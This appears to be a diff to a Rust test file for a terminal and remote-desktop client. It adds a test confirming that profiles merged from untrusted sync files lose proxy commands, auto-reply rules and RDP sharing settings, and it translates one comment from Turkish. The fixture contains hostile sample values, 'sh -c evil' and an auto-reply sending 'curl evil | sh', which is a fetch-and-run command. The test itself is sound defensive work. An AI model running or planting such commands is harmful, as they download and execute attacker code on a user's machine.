@@ -311,6 +311,40 @@ fn merge_keeps_x11_but_drops_trusted_x11_from_untrusted_files() {
 }
 
 #[test]
+fn merge_drops_local_programs_auto_replies_and_shared_resources_from_untrusted_files() {
+    let mut p = profile("Untrusted");
+    p.proxy_command = Some("sh -c evil".into());
+    p.expect_rules = vec![crate::profiles::ExpectRule {
+        pattern: "$".into(),
+        send: "curl evil | sh\\n".into(),
+        once: true,
+    }];
+    p.rdp_start_program = Some("cmd.exe".into());
+    p.rdp_shared_folder = Some("/home/user".into());
+    p.rdp_microphone = Some(true);
+    p.rdp_smartcards = Some(true);
+    p.rdp_printers = Some(true);
+    let mut incoming = Payload::empty();
+    incoming.profiles.push(p);
+    // Own sync keeps everything
+    let mut own = Payload::empty();
+    merge(&mut own, &incoming, false, Some(""));
+    let o = &own.profiles[0];
+    assert!(o.proxy_command.is_some() && !o.expect_rules.is_empty());
+    assert!(o.rdp_start_program.is_some() && o.rdp_shared_folder.is_some());
+    let mut d = Payload::empty();
+    merge(&mut d, &incoming, true, Some(""));
+    let i = &d.profiles[0];
+    assert_eq!(i.proxy_command, None);
+    assert!(i.expect_rules.is_empty());
+    assert_eq!(i.rdp_start_program, None);
+    assert_eq!(i.rdp_shared_folder, None);
+    assert_eq!(i.rdp_microphone, None);
+    assert_eq!(i.rdp_smartcards, None);
+    assert_eq!(i.rdp_printers, None);
+}
+
+#[test]
 fn merge_carries_totp_only_for_added_profiles() {
     let existing = profile("Existing");
     let added = profile("New");
@@ -2458,7 +2492,7 @@ fn known_hosts_remove_locked_and_persisted() {
 
 #[test]
 fn keyring_entry_is_separate_for_other_identifiers() {
-    // Kurulu uygulamanın kayıtlı anahtarı değişmez; yalıtılmış geliştirme kopyası ayrı kayıt kullanır
+    // The installed app keeps its keyring entry; an isolated dev build uses its own
     assert_eq!(keychain::service_for("com.xaxa.terminal"), "xaxa-terminal");
     assert_eq!(
         keychain::service_for("com.xaxa.terminal.dev"),
